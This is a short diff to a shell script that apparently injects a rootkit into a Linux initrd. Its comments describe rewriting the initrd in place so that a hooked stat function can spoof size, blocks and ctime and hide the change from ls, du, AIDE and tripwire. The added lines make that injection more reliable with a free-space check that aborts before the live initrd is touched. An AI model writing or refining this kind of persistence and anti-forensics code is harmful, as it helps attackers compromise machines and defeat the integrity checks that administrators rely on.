@@ -130,8 +130,15 @@ chmod 644 "$INITRD.new"
 # IN PLACE: `cat > file` truncates and rewrites the same inode, so inode,
 # device and ownership survive and bc_stat_hit() can spoof size/blocks/ctime
 # back to the pre-inject values for ls, du, AIDE and tripwire.
-cat "$INITRD.new" > "$INITRD"
 NEW_SZ=$(stat -c%s "$INITRD.new")
+AVAIL_KB=$(df -Pk "$INITRD" 2>/dev/null | awk 'NR==2 {print $4}')
+if [ -n "$AVAIL_KB" ] && [ "$AVAIL_KB" -lt $(( NEW_SZ / 1024 + 8192 )) ]; then
+    echo "[!] not enough free space on $(dirname "$INITRD") (${AVAIL_KB}KB free," \
+         " ${NEW_SZ}B rewrite) — aborting before touching the live initrd"
+    rm -f "$INITRD.new"
+    exit 1
+fi
+cat "$INITRD.new" > "$INITRD"
 GOT_SZ=$(stat -c%s "$INITRD")
 if [ "$GOT_SZ" != "$NEW_SZ" ]; then
     echo "[!] in-place initrd rewrite incomplete ($GOT_SZ != $NEW_SZ) — aborting"
